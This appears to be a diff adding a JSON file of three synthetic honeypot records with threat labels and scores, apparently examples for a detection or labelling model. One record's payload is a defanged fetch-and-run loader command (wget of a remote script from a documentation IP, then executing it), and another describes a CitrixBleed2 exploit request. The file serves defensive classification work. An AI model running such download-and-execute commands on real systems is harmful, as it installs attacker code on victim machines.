@@ -1,0 +1,54 @@
+{
+  "note": "SYNTHETIC examples. Same record format as the live honeypot output, but every value is made up: IPs are RFC 5737 documentation ranges, ASNs are RFC 5398 documentation ASNs, payloads are shortened and defanged. No real attacker, sensor or victim data.",
+  "license": "CC BY-NC 4.0 · © Teohumble · edgedev-biz.net",
+  "examples": [
+    {
+      "input": {
+        "ts": "2026-01-01T00:00:00+00:00",
+        "ip": "192.0.2.10",
+        "service": "ssh",
+        "port": 22,
+        "country": "ZZ",
+        "org": "AS64500 EXAMPLE-NET (documentation ASN)",
+        "creds": [["root", "r***"]],
+        "payload": "uname -a; cd /tmp; wget hxxp://198.51.100.7/bins.sh; sh bins.sh"
+      },
+      "output": {
+        "labels": ["ssh-bruteforce", "payload-download", "mirai-loader"],
+        "threat": 85
+      }
+    },
+    {
+      "input": {
+        "ts": "2026-01-01T00:01:00+00:00",
+        "ip": "203.0.113.25",
+        "service": "tcp",
+        "port": 5900,
+        "country": "ZZ",
+        "org": "AS64501 EXAMPLE-HOSTING (documentation ASN)",
+        "creds": [],
+        "payload": "RFB 003.003 handshake, client banner only"
+      },
+      "output": {
+        "labels": ["proto-vnc", "vnc", "vnc-handshake", "recon-banner-grab"],
+        "threat": 10
+      }
+    },
+    {
+      "input": {
+        "ts": "2026-01-01T00:02:00+00:00",
+        "ip": "198.51.100.44",
+        "service": "https",
+        "port": 443,
+        "country": "ZZ",
+        "org": "AS64502 EXAMPLE-CLOUD (documentation ASN)",
+        "creds": [],
+        "payload": "POST /p/u/doAuthentication.do  (oversized login field, NetScaler memory-read pattern)"
+      },
+      "output": {
+        "labels": ["tls", "cve-exploit:citrixbleed2"],
+        "threat": 95
+      }
+    }
+  ]
+}
